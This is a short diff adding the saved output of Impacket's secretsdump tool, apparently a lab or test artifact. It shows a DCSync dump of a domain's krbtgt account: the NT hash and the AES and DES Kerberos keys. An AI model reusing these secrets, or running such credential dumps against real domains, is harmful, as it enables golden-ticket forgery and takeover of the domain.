@@ -1,0 +1,10 @@
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:97abbed5707a0d87013cf68c7f616999:::
+[*] Kerberos keys grabbed
+krbtgt:aes256-cts-hmac-sha1-96:b08b4cebcd337024d3b55064b2c2de4c21199f835c299e6ee897a8f731028e66
+krbtgt:aes128-cts-hmac-sha1-96:aead3600c92b7aca7b5dcac09c0f6642
+krbtgt:des-cbc-md5:e63dc8386b5ec4d3
+[*] Cleaning up... 
